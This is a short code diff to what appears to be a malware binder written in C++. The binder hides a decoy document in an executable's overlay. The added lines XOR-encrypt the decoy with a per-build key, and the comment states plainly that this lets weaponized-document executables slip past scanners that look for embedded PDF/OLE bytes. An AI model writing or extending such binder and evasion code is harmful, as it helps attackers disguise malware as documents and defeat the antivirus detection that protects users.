@@ -110,6 +110,12 @@ static bool ReadOverlay(HANDLE file, BinderMeta& meta, std::vector<BYTE>& decoy)
     DWORD bytesRead = 0;
     if (!ReadFile(file, decoy.data(), static_cast<DWORD>(decoy.size()), &bytesRead, NULL) || bytesRead != decoy.size()) return false;
 
+    // The decoy rides encrypted in the overlay: raw PDF/OLE bytes inside a PE
+    // are the classic weaponized-document shape scanners key on. The per-build
+    // key lives in reserved0.
+    const BYTE key = static_cast<BYTE>(meta.reserved0 & 0xFF);
+    for (BYTE& b : decoy) b ^= key;
+
     return true;
 }
 
